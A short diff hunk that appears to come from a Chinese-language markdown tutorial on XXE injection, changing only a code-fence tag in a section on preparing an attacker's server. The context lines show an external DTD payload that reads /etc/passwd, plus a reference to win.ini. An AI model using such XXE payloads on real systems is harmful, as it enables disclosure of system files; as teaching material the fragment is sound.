@@ -35,7 +35,7 @@ file:///C:/windows/win.ini
 
 ### 2. 攻击者服务端准备
 
-```
+```text
 # xxe.dtd
 <!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % dtd SYSTEM "data://text/plain,%file;">
